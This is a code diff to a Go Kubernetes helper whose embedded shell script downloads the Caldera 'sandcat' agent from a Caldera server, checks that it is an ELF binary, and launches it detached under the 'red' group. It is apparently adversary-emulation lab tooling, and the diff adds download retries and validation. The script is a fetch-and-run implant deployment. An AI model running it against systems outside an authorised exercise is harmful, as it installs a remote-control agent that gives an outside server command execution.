@@ -90,13 +90,27 @@ func (k *Kube) Exec(ctx context.Context, ns, pod, container string, cmd []string
 const installScript = `set -e
 cd /tmp
 U=http://caldera:8888
-if command -v curl >/dev/null 2>&1; then
-  curl -sf -X POST -H "file:sandcat.go" -H "platform:linux" "$U/file/download" -o sandcat
-elif command -v wget >/dev/null 2>&1; then
-  wget -q --header="file:sandcat.go" --header="platform:linux" --post-data="" -O sandcat "$U/file/download"
-else
-  echo "neither curl nor wget is available" >&2; exit 3
-fi
+# Caldera compiles the agent on the first request, which can take a while and can drop the connection
+# part way, so download with retries and a generous timeout, then check the file is a real binary.
+dl() {
+  if command -v curl >/dev/null 2>&1; then
+    curl -fsS --retry 5 --retry-all-errors --retry-delay 5 --max-time 300 \
+      -X POST -H "file:sandcat.go" -H "platform:linux" "$U/file/download" -o sandcat
+  elif command -v wget >/dev/null 2>&1; then
+    wget -q --tries=5 --timeout=300 --header="file:sandcat.go" --header="platform:linux" \
+      --post-data="" -O sandcat "$U/file/download"
+  else
+    echo "neither curl nor wget is available" >&2; return 3
+  fi
+}
+for try in 1 2 3; do
+  rm -f sandcat
+  if dl && [ -s sandcat ]; then break; fi
+  echo "download attempt $try failed (rc for the tool above), size $(wc -c < sandcat 2>/dev/null || echo 0)" >&2
+  sleep 5
+done
+[ -s sandcat ] || { echo "sandcat did not download or was empty" >&2; exit 4; }
+head -c 4 sandcat | od -An -tx1 | grep -q "7f 45 4c 46" || { echo "downloaded file is not an ELF binary:" >&2; head -c 200 sandcat >&2; exit 5; }
 chmod +x sandcat
 if command -v setsid >/dev/null 2>&1; then
   setsid ./sandcat -server "$U" -group red </dev/null >/tmp/sandcat.log 2>&1 &
